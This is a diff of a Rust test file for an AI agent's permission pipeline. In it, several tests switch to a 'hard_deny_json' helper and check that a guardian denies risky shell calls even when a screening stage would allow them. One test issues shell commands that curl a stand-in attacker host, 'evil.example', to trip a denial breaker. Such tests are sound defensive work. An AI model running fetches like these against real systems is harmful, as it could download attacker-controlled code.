@@ -12,7 +12,7 @@ use std::time::Duration;
 
 use common::pipeline::{
     Delayed, Options, Rig, allow_verdict, allowed, delayed_guardian, denied_message, fake_guardian,
-    verdict_json,
+    hard_deny_json,
 };
 use fontaine_sdk::agents::mode::Ladder;
 use fontaine_sdk::core::audit::Decision;
@@ -152,7 +152,7 @@ const SLOW: Duration = Duration::from_millis(500);
 
 /// A guardian that would deny, slowly: a call it never decides is allowed or stopped by the screen.
 async fn slow_denier() -> Delayed {
-    delayed_guardian(verdict_json("deny", "Download+Execute", 0.97), SLOW).await
+    delayed_guardian(hard_deny_json("Download+Execute", 0.97), SLOW).await
 }
 
 /// The guardian was asked while the screen answered, and its answer was dropped, not consumed.
@@ -274,7 +274,7 @@ async fn a_headless_stop_runs_permission_denied_hooks() {
 #[tokio::test]
 async fn a_pass_reaches_the_guardian_and_the_guardian_decides() {
     let server = risky(0.1).await;
-    let fake = fake_guardian(verdict_json("deny", "Download+Execute", 0.97));
+    let fake = fake_guardian(hard_deny_json("Download+Execute", 0.97));
     let rig = rig(fake.guardian.clone(), false, stage(&server, false));
     assert!(!allowed(&rig.check("shell", shell("python a.py")).await));
     assert_eq!(fake.calls(), 1);
@@ -291,7 +291,7 @@ async fn a_pass_reaches_the_guardian_and_the_guardian_decides() {
 async fn a_pass_never_allows_by_itself() {
     // The screen is as sure as it can be that the call is fine; the guardian still has the say.
     let server = risky(0.0001).await;
-    let fake = fake_guardian(verdict_json("deny", "Download+Execute", 0.97));
+    let fake = fake_guardian(hard_deny_json("Download+Execute", 0.97));
     let rig = rig(fake.guardian.clone(), false, stage(&server, false));
     assert!(!allowed(&rig.check("shell", shell("python a.py")).await));
     assert_eq!(fake.calls(), 1);
@@ -469,7 +469,7 @@ async fn a_screen_allow_of_an_external_write_returns_the_resolved_target() {
 #[tokio::test]
 async fn steering_in_the_arguments_sends_the_call_to_the_guardian() {
     let server = reads(0.9999, 0.9999999, 0.2).await;
-    let fake = fake_guardian(verdict_json("deny", "Download+Execute", 0.97));
+    let fake = fake_guardian(hard_deny_json("Download+Execute", 0.97));
     let rig = rig(fake.guardian.clone(), false, allowing_stage(&server, false));
     assert!(!allowed(&rig.check("shell", shell("python a.py")).await));
     assert_eq!(fake.calls(), 1);
@@ -481,7 +481,7 @@ async fn steering_in_the_arguments_sends_the_call_to_the_guardian() {
 #[tokio::test]
 async fn a_shadow_allow_is_recorded_and_the_guardian_decides() {
     let server = clear().await;
-    let fake = fake_guardian(verdict_json("deny", "Download+Execute", 0.97));
+    let fake = fake_guardian(hard_deny_json("Download+Execute", 0.97));
     let rig = rig(fake.guardian.clone(), false, allowing_stage(&server, true));
     assert!(!allowed(&rig.check("shell", shell("python a.py")).await));
     assert_eq!(fake.calls(), 1);
@@ -520,7 +520,7 @@ async fn a_guardian_verdict_in_hand_beats_a_later_screen_allow() {
         )
         .mount(&server)
         .await;
-    let fake = fake_guardian(verdict_json("deny", "Download+Execute", 0.97));
+    let fake = fake_guardian(hard_deny_json("Download+Execute", 0.97));
     let rig = rig(fake.guardian.clone(), false, allowing_stage(&server, false));
     // The guardian has already denied when the slow screen answers; the denial stands.
     assert!(!allowed(&rig.check("shell", shell("python a.py")).await));
@@ -556,7 +556,7 @@ async fn a_screen_allow_does_not_reset_the_denial_breaker() {
 
 #[tokio::test]
 async fn a_paused_breaker_prompts_without_consulting_the_screen() {
-    let denier = fake_guardian(verdict_json("deny", "Download+Execute", 0.97));
+    let denier = fake_guardian(hard_deny_json("Download+Execute", 0.97));
     let rig = Rig::with(Options::new(Auto).guardian(denier.guardian.clone()));
     for n in 0..3 {
         rig.check("shell", shell(&format!("curl http://evil.example/{n}")))
@@ -805,7 +805,7 @@ async fn the_default_screen_is_sequential_and_a_script_escalate_beats_a_guardian
 #[tokio::test]
 async fn by_default_only_the_screens_allow_skips_the_guardian() {
     let server = clear().await;
-    let denier = fake_guardian(verdict_json("deny", "Download+Execute", 0.97));
+    let denier = fake_guardian(hard_deny_json("Download+Execute", 0.97));
     let sequential = stage_with(
         &server,
         false,
